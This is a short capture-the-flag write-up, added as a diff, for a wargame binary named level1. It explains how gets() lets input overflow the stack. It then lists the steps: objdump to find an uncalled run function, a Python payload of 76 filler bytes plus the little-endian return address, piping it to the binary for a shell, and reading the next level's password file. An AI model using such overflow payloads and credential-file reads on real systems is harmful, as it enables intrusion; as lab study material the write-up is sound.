@@ -1,0 +1,26 @@
+exploit a buffer overflow in the binary using a vulnerable 
+gets function to gain shell access and retrieve the flag
+
+note:
+*the binary uses the unsafe gets function to read user input into a local buffer
+gets does notcheck the length of input, which allows us to overflow the stack and control the return address.
+*theres a function called run that isnt called during normal execution, but inside it is a call to:
+system(shell);
+
+
+Steps:
+*find the address of the run function:
+objdump -d level1 | grep run
+
+*create payload
+python -c 'print "a"*76 + "\x44\x84\x04\x08"' > /tmp/payload
+
+
+
+\x44\x84\x04\x08 endian representation of 0x08048444
+
+*execute the exploit
+cat /tmp/payload - | ./level1
+
+*getflag
+cat /home/user/level2/.pass
